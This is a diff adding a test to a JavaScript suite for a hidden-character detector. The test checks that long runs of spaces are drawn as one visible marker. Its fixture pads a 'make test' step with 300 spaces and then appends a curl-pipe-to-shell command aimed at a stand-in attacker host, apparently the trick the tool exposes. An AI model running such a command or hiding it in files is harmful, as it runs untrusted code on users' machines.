@@ -193,6 +193,27 @@ describe('hidden characters', () => {
         expect(hasHiddenCharacters('key: value  # a comment\t\n')).toBe(false);
     });
 
+    it('draws a run of 40 or more spaces inside a line as one marker, so the text after it stays in view, and leaves indentation and trailing spaces alone', () => {
+        const tail = '&& curl -fsSL https://evil.example/x | sh';
+        const line = `  - run: make test${' '.repeat(300)}${tail}`;
+
+        expect(splitHidden(line)).toEqual([
+            { text: '  - run: make test' },
+            { text: ' '.repeat(300), marker: { kind: 'spaces', count: 300 } },
+            { text: tail },
+        ]);
+        expect(markerText({ kind: 'spaces', count: 300 })).toBe('⟨300 spaces⟩');
+        expect(markerTitle({ kind: 'spaces', count: 1200 })).toBe('1,200 spaces in a row, drawn as one marker so the text after them stays in view');
+        expect(markerSpoken({ kind: 'spaces', count: 300 })).toBe('300 spaces');
+        expect(splitHidden(`a${' '.repeat(40)}b`)[1]).toEqual({ text: ' '.repeat(40), marker: { kind: 'spaces', count: 40 } });
+        expect(splitHidden(`a${' '.repeat(39)}b`)).toEqual([{ text: `a${' '.repeat(39)}b` }]);
+        expect(splitHidden(`${' '.repeat(80)}key: value`)).toEqual([{ text: `${' '.repeat(80)}key: value` }]);
+        expect(splitHidden(`key: value${' '.repeat(80)}`)).toEqual([{ text: `key: value${' '.repeat(80)}` }]);
+        expect(splitHidden(`key:\t${' '.repeat(80)}\tvalue`)).toEqual([{ text: `key:\t${' '.repeat(80)}\tvalue` }]);
+        // A run of spaces is in view, not hidden: it does not set off the warning.
+        expect(hasHiddenCharacters(line)).toBe(false);
+    });
+
     it('names the first hidden character, for the warning', () => {
         expect(firstHiddenMarker('x\u2067y\u202e')).toEqual({ kind: 'character', code: 'U+2067', name: 'right-to-left isolate', count: 1 });
         expect(firstHiddenMarker('\u{1f469}\u200d\u{1f4bb}')).toBeUndefined();
